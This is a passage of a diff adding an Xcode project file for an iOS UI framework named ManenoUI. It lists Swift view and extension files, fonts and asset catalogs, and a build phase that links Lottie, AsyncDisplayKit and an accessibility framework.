+		5B17978C29DB19B40045B2AB /* UIFont+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIFont+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17978D29DB19B40045B2AB /* UIDevice+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIDevice+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17978E29DB19B40045B2AB /* UIImage+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIImage+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17978F29DB19B40045B2AB /* UIColor+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIColor+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979029DB19B40045B2AB /* UIBezierPath+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIBezierPath+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979129DB19B40045B2AB /* CAGradientLayer+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "CAGradientLayer+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979229DB19B40045B2AB /* UIButton+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIButton+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979329DB19B40045B2AB /* UIImageView+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIImageView+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979429DB19B40045B2AB /* UIViewController+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIViewController+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979529DB19B40045B2AB /* UIView+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UIView+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979629DB19B40045B2AB /* CAShapeLayer+Extension.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "CAShapeLayer+Extension.swift"; sourceTree = "<group>"; };
+		5B17979729DB19B40045B2AB /* UILabel+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UILabel+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979929DB19B40045B2AB /* NSAttributedString+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "NSAttributedString+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979A29DB19B40045B2AB /* Double+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "Double+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979B29DB19B40045B2AB /* String+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "String+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979C29DB19B40045B2AB /* DispatchQueue+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "DispatchQueue+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979D29DB19B40045B2AB /* DispatchTime+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "DispatchTime+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B17979F29DB19B40045B2AB /* ASTextNode+ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "ASTextNode+ManenoUI.swift"; sourceTree = "<group>"; };
+		5B1797A229DB19B40045B2AB /* ChallengeListVC.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChallengeListVC.swift; sourceTree = "<group>"; };
+		5B1797A429DB19B40045B2AB /* ChallengeCell.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = ChallengeCell.xib; sourceTree = "<group>"; };
+		5B1797A529DB19B40045B2AB /* ChallengeCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChallengeCell.swift; sourceTree = "<group>"; };
+		5B1797A629DB19B40045B2AB /* ManenoPopupAction.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoPopupAction.swift; sourceTree = "<group>"; };
+		5B1797A729DB19B40045B2AB /* ManenoPopupVCFactory.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoPopupVCFactory.swift; sourceTree = "<group>"; };
+		5B1797A829DB19B40045B2AB /* ManenoPopupVC.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoPopupVC.swift; sourceTree = "<group>"; };
+		5B1797A929DB19B40045B2AB /* SipmleViewCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = SipmleViewCell.swift; sourceTree = "<group>"; };
+		5B1797AC29DB19B40045B2AB /* ChapterCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChapterCell.swift; sourceTree = "<group>"; };
+		5B1797AD29DB19B40045B2AB /* ChapterCell.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = ChapterCell.xib; sourceTree = "<group>"; };
+		5B1797AE29DB19B40045B2AB /* ChaptersListVC.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChaptersListVC.swift; sourceTree = "<group>"; };
+		5B1797B029DB19B40045B2AB /* ChooseLexileLevelViews.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChooseLexileLevelViews.swift; sourceTree = "<group>"; };
+		5B1797B129DB19B40045B2AB /* LexileLevelView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = LexileLevelView.swift; sourceTree = "<group>"; };
+		5B1797B229DB19B40045B2AB /* PopupContainerView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = PopupContainerView.swift; sourceTree = "<group>"; };
+		5B1797B429DB19B40045B2AB /* ManenoSetingsItemView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoSetingsItemView.swift; sourceTree = "<group>"; };
+		5B1797B529DB19B40045B2AB /* UITabBarItem+UIKit.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = "UITabBarItem+UIKit.swift"; sourceTree = "<group>"; };
+		5B1797B629DB19B40045B2AB /* ManenoSettingsTabBar.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoSettingsTabBar.swift; sourceTree = "<group>"; };
+		5B1797B729DB19B40045B2AB /* PopupEmbededCollectionView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = PopupEmbededCollectionView.swift; sourceTree = "<group>"; };
+		5B1797B929DB19B40045B2AB /* UserSuggestionView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = UserSuggestionView.swift; sourceTree = "<group>"; };
+		5B1797BA29DB19B40045B2AB /* AllUserLevelView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = AllUserLevelView.swift; sourceTree = "<group>"; };
+		5B1797BB29DB19B40045B2AB /* UserQuizView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = UserQuizView.swift; sourceTree = "<group>"; };
+		5B1797BC29DB19B40045B2AB /* QuizItemView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = QuizItemView.swift; sourceTree = "<group>"; };
+		5B1797BD29DB19B40045B2AB /* UserLevelView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = UserLevelView.swift; sourceTree = "<group>"; };
+		5B1797BE29DB19B40045B2AB /* UserLevelView2.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = UserLevelView2.swift; sourceTree = "<group>"; };
+		5B1797BF29DB19B40045B2AB /* KidsLevelView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = KidsLevelView.swift; sourceTree = "<group>"; };
+		5B1797C129DB19B40045B2AB /* FeaturesDescriptionsView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = FeaturesDescriptionsView.swift; sourceTree = "<group>"; };
+		5B1797C229DB19B40045B2AB /* FeatureView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = FeatureView.swift; sourceTree = "<group>"; };
+		5B1797C329DB19B40045B2AB /* PremiumDescriptionView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = PremiumDescriptionView.swift; sourceTree = "<group>"; };
+		5B1797C529DB19B40045B2AB /* AllSubscriptionsView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = AllSubscriptionsView.swift; sourceTree = "<group>"; };
+		5B1797C629DB19B40045B2AB /* SubscriptionPlanView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = SubscriptionPlanView.swift; sourceTree = "<group>"; };
+		5B1797C829DB19B40045B2AB /* AssociatedAccountCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = AssociatedAccountCell.swift; sourceTree = "<group>"; };
+		5B1797C929DB19B40045B2AB /* AssociatedAccountPopupView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = AssociatedAccountPopupView.swift; sourceTree = "<group>"; };
+		5B1797CA29DB19B40045B2AB /* ChildAccountCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChildAccountCell.swift; sourceTree = "<group>"; };
+		5B1797CB29DB19B40045B2AB /* PopupEquipmentView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = PopupEquipmentView.swift; sourceTree = "<group>"; };
+		5B1797CC29DB19B40045B2AB /* QuizResultView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = QuizResultView.swift; sourceTree = "<group>"; };
+		5B1797CE29DB19B40045B2AB /* BookTransitionHandler.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BookTransitionHandler.swift; sourceTree = "<group>"; };
+		5B1797D029DB19B40045B2AB /* TopCloudTransitionViewsConstructor.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = TopCloudTransitionViewsConstructor.swift; sourceTree = "<group>"; };
+		5B1797D129DB19B40045B2AB /* CloudTransition.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CloudTransition.swift; sourceTree = "<group>"; };
+		5B1797D229DB19B40045B2AB /* TopCloudTransition.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = TopCloudTransition.swift; sourceTree = "<group>"; };
+		5B1797D329DB19B40045B2AB /* CloudTransitionViewsConstructor.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CloudTransitionViewsConstructor.swift; sourceTree = "<group>"; };
+		5B1797D429DB19B40045B2AB /* BookTransitionAnimator.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BookTransitionAnimator.swift; sourceTree = "<group>"; };
+		5B1797D629DB19B40045B2AB /* BadgeView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BadgeView.swift; sourceTree = "<group>"; };
+		5B1797D729DB19B40045B2AB /* RatingView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = RatingView.swift; sourceTree = "<group>"; };
+		5B1797D829DB19B40045B2AB /* CounterView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CounterView.swift; sourceTree = "<group>"; };
+		5B1797D929DB19B40045B2AB /* ExercitationView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ExercitationView.swift; sourceTree = "<group>"; };
+		5B1797DB29DB19B40045B2AB /* PopupResultQuizView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = PopupResultQuizView.swift; sourceTree = "<group>"; };
+		5B1797DC29DB19B40045B2AB /* ResultQuizViewCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ResultQuizViewCell.swift; sourceTree = "<group>"; };
+		5B1797DD29DB19B40045B2AB /* ChallengeInfoView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ChallengeInfoView.swift; sourceTree = "<group>"; };
+		5B1797DE29DB19B40045B2AB /* ProgressViewCell.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ProgressViewCell.swift; sourceTree = "<group>"; };
+		5B1797DF29DB19B40045B2AB /* ProgressCollectionView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ProgressCollectionView.swift; sourceTree = "<group>"; };
+		5B1797E129DB19B40045B2AB /* BookAnimationViewFactory.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BookAnimationViewFactory.swift; sourceTree = "<group>"; };
+		5B1797E229DB19B40045B2AB /* BookAnimationSheetData.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BookAnimationSheetData.swift; sourceTree = "<group>"; };
+		5B1797E329DB19B40045B2AB /* BookAnimationView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BookAnimationView.swift; sourceTree = "<group>"; };
+		5B1797E429DB19B40045B2AB /* HapticManger.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = HapticManger.swift; sourceTree = "<group>"; };
+		5B1797E729DB19B40045B2AB /* CoinCountView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CoinCountView.swift; sourceTree = "<group>"; };
+		5B1797E829DB19B40045B2AB /* CoinCountView.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = CoinCountView.xib; sourceTree = "<group>"; };
+		5B1797E929DB19B40045B2AB /* CoinsNavigationBarView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CoinsNavigationBarView.swift; sourceTree = "<group>"; };
+		5B1797EA29DB19B40045B2AB /* PlainBorderedView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = PlainBorderedView.swift; sourceTree = "<group>"; };
+		5B1797EC29DB19B40045B2AB /* RewardCountView.xib */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = file.xib; path = RewardCountView.xib; sourceTree = "<group>"; };
+		5B1797ED29DB19B40045B2AB /* ManenoUI.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoUI.swift; sourceTree = "<group>"; };
+		5B1797EE29DB19B40045B2AB /* RoundedView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = RoundedView.swift; sourceTree = "<group>"; };
+		5B1797EF29DB19B40045B2AB /* UserBarView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = UserBarView.swift; sourceTree = "<group>"; };
+		5B1797F029DB19B40045B2AB /* ManenoGradientView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoGradientView.swift; sourceTree = "<group>"; };
+		5B1797F129DB19B40045B2AB /* CustomPlanView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CustomPlanView.swift; sourceTree = "<group>"; };
+		5B1797F229DB19B40045B2AB /* RoundedLabel.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = RoundedLabel.swift; sourceTree = "<group>"; };
+		5B1797F329DB19B40045B2AB /* BackgroundAnimationView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BackgroundAnimationView.swift; sourceTree = "<group>"; };
+		5B1797F529DB19B40045B2AB /* CounterLabel.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CounterLabel.swift; sourceTree = "<group>"; };
+		5B1797F629DB19B40045B2AB /* UserPicBarView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = UserPicBarView.swift; sourceTree = "<group>"; };
+		5B1797F729DB19B40045B2AB /* ManenoCallReadingView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoCallReadingView.swift; sourceTree = "<group>"; };
+		5B1797F829DB19B40045B2AB /* ManenoDoubleSideButton.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoDoubleSideButton.swift; sourceTree = "<group>"; };
+		5B1797F929DB19B40045B2AB /* CallRecordingView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CallRecordingView.swift; sourceTree = "<group>"; };
+		5B1797FA29DB19B40045B2AB /* ManenoClockIndicatorView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoClockIndicatorView.swift; sourceTree = "<group>"; };
+		5B1797FB29DB19B40045B2AB /* ManenoReadingBarView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoReadingBarView.swift; sourceTree = "<group>"; };
+		5B1797FE29DB19B40045B2AB /* ManenoCollectionCellNodeVM.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoCollectionCellNodeVM.swift; sourceTree = "<group>"; };
+		5B1797FF29DB19B40045B2AB /* ManenoCollectionCellNode.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoCollectionCellNode.swift; sourceTree = "<group>"; };
+		5B17980029DB19B40045B2AB /* ManenoHeaderBookTableNode.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoHeaderBookTableNode.swift; sourceTree = "<group>"; };
+		5B17980229DB19B40045B2AB /* ManenoHeaderTitleCellNode.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoHeaderTitleCellNode.swift; sourceTree = "<group>"; };
+		5B17980329DB19B40045B2AB /* ManenoHeaderStackCellNode.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ManenoHeaderStackCellNode.swift; sourceTree = "<group>"; };
+		5B17980529DB19B40045B2AB /* QuizProgressBarView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = QuizProgressBarView.swift; sourceTree = "<group>"; };
+		5B17980629DB19B40045B2AB /* QuizProgressView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = QuizProgressView.swift; sourceTree = "<group>"; };
+		5B17980729DB19B40045B2AB /* CircleProgressIndicatorView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CircleProgressIndicatorView.swift; sourceTree = "<group>"; };
+		5B1798C629DB19C20045B2AB /* Baloo-Regular.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Baloo-Regular.ttf"; sourceTree = "<group>"; };
+		5B1798C729DB19C20045B2AB /* Montserrat-LightItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-LightItalic.ttf"; sourceTree = "<group>"; };
+		5B1798C829DB19C20045B2AB /* Montserrat-Medium.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Medium.ttf"; sourceTree = "<group>"; };
+		5B1798C929DB19C20045B2AB /* Montserrat-BoldItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-BoldItalic.ttf"; sourceTree = "<group>"; };
+		5B1798CA29DB19C20045B2AB /* Montserrat-Light.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Light.ttf"; sourceTree = "<group>"; };
+		5B1798CB29DB19C20045B2AB /* ManenoUIColors.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; path = ManenoUIColors.xcassets; sourceTree = "<group>"; };
+		5B1798CC29DB19C20045B2AB /* Montserrat-ThinItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-ThinItalic.ttf"; sourceTree = "<group>"; };
+		5B1798CD29DB19C20045B2AB /* Montserrat-ExtraLight.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-ExtraLight.ttf"; sourceTree = "<group>"; };
+		5B1798CE29DB19C20045B2AB /* Montserrat-Thin.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Thin.ttf"; sourceTree = "<group>"; };
+		5B1798CF29DB19C20045B2AB /* Montserrat-Bold.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Bold.ttf"; sourceTree = "<group>"; };
+		5B1798D029DB19C20045B2AB /* Montserrat-MediumItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-MediumItalic.ttf"; sourceTree = "<group>"; };
+		5B1798D129DB19C20045B2AB /* Schoolbell.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = Schoolbell.ttf; sourceTree = "<group>"; };
+		5B1798D229DB19C20045B2AB /* Montserrat-BlackItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-BlackItalic.ttf"; sourceTree = "<group>"; };
+		5B1798D329DB19C20045B2AB /* Montserrat-SemiBold.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-SemiBold.ttf"; sourceTree = "<group>"; };
+		5B1798D429DB19C20045B2AB /* Montserrat-ExtraLightItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-ExtraLightItalic.ttf"; sourceTree = "<group>"; };
+		5B1798D529DB19C20045B2AB /* Montserrat-ExtraBold.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-ExtraBold.ttf"; sourceTree = "<group>"; };
+		5B1798D629DB19C20045B2AB /* Montserrat-Black.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Black.ttf"; sourceTree = "<group>"; };
+		5B1798D729DB19C20045B2AB /* Montserrat-Regular.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Regular.ttf"; sourceTree = "<group>"; };
+		5B1798D829DB19C20045B2AB /* Montserrat-Italic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-Italic.ttf"; sourceTree = "<group>"; };
+		5B1798D929DB19C20045B2AB /* ManenoUIImages.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; path = ManenoUIImages.xcassets; sourceTree = "<group>"; };
+		5B1798DA29DB19C20045B2AB /* Montserrat-SemiBoldItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-SemiBoldItalic.ttf"; sourceTree = "<group>"; };
+		5B1798DB29DB19C20045B2AB /* Montserrat-ExtraBoldItalic.ttf */ = {isa = PBXFileReference; lastKnownFileType = file; path = "Montserrat-ExtraBoldItalic.ttf"; sourceTree = "<group>"; };
+		5B1798F329DB19D30045B2AB /* NetworkImageView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = NetworkImageView.swift; sourceTree = "<group>"; };
+		5B1798F429DB19D30045B2AB /* KeyboardHandler.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = KeyboardHandler.swift; sourceTree = "<group>"; };
+		5B1798F829DB19E20045B2AB /* Lottie.xcframework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.xcframework; name = Lottie.xcframework; path = ../../Carthage/Build/Lottie.xcframework; sourceTree = "<group>"; };
+		5B1798FC29DB19E90045B2AB /* ManenoAccessibility.xcframework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.xcframework; name = ManenoAccessibility.xcframework; path = ../../Carthage/Build/ManenoAccessibility.xcframework; sourceTree = "<absolute>"; };
+		5B17990029DB1A280045B2AB /* AsyncDisplayKit.xcframework */ = {isa = PBXFileReference; lastKnownFileType = wrapper.xcframework; name = AsyncDisplayKit.xcframework; path = ../../Carthage/Build/AsyncDisplayKit.xcframework; sourceTree = "<group>"; };
+		5B209AA62A407D7100610728 /* Extensions.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = Extensions.swift; sourceTree = "<group>"; };
+		5B209AA72A407D7100610728 /* AnimationHelper.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = AnimationHelper.swift; sourceTree = "<group>"; };
+		5B209AA82A407D7100610728 /* BarProgressView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = BarProgressView.swift; sourceTree = "<group>"; };
+		5B209AA92A407D7100610728 /* ActivityAnimationHelper.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ActivityAnimationHelper.swift; sourceTree = "<group>"; };
+		5B209AAA2A407D7100610728 /* CircleProgressView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = CircleProgressView.swift; sourceTree = "<group>"; };
+		5B209AAB2A407D7100610728 /* OrbitActivityIndicatorView.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = OrbitActivityIndicatorView.swift; sourceTree = "<group>"; };
+		5B209AB22A407D7700610728 /* ProgressStyleKit.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ProgressStyleKit.swift; sourceTree = "<group>"; };
+		5B209AB32A407D7800610728 /* ActivityStyleKit.swift */ = {isa = PBXFileReference; fileEncoding = 4; lastKnownFileType = sourcecode.swift; path = ActivityStyleKit.swift; sourceTree = "<group>"; };
+		5BBEF5102AFE925E003BCD61 /* SlotTextField.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = SlotTextField.swift; sourceTree = "<group>"; };
+		5BEA17372AEFF6AC002CB2E9 /* QuizHorizontalOptionsView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = QuizHorizontalOptionsView.swift; sourceTree = "<group>"; };
+/* End PBXFileReference section */
+
+/* Begin PBXFrameworksBuildPhase section */
+		5B17971329DB196B0045B2AB /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				5B1798FD29DB19E90045B2AB /* ManenoAccessibility.xcframework in Frameworks */,
+				5B17990129DB1A280045B2AB /* AsyncDisplayKit.xcframework in Frameworks */,
+				5B1798F929DB19E20045B2AB /* Lottie.xcframework in Frameworks */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXFrameworksBuildPhase section */
+
+/* Begin PBXGroup section */
+		5B17970C29DB196B0045B2AB = {
+			isa = PBXGroup;
+			children = (
+				5B17980829DB19B40045B2AB /* Assets */,
+				5B17972029DB19B30045B2AB /* Classes */,
+				5B1798C529DB19C20045B2AB /* Resources */,
+				5B1798F229DB19D30045B2AB /* Utils */,
+				5B17971929DB196B0045B2AB /* ManenoUI.h */,
+				5B17971729DB196B0045B2AB /* Products */,
+				5B1798F729DB19E20045B2AB /* Frameworks */,
+			);
+			sourceTree = "<group>";
+		};
+		5B17971729DB196B0045B2AB /* Products */ = {
+			isa = PBXGroup;
+			children = (
+				5B17971629DB196B0045B2AB /* ManenoUI.framework */,
+			);
+			name = Products;
+			sourceTree = "<group>";
+		};
+		5B17972029DB19B30045B2AB /* Classes */ = {
+			isa = PBXGroup;
+			children = (
+				5B209AA52A407D5900610728 /* ProgressIndicator */,
+				5B17972129DB19B30045B2AB /* QuizOptions */,
+				5B17972429DB19B30045B2AB /* ManenoTabBar */,
+				5B17972629DB19B30045B2AB /* Collection */,
+				5B17974329DB19B30045B2AB /* Buttons */,
+				5B17975329DB19B30045B2AB /* Textfields */,
+				5B17975E29DB19B30045B2AB /* ManenoDisplayNodes */,
+				5B17977329DB19B30045B2AB /* TreasureRewardsView */,
+				5B17977629DB19B30045B2AB /* Slider */,
+				5B17977C29DB19B30045B2AB /* UserNarrationCell */,
+				5B17977F29DB19B40045B2AB /* Other elements1 */,
+				5B17978429DB19B40045B2AB /* TextStyle */,
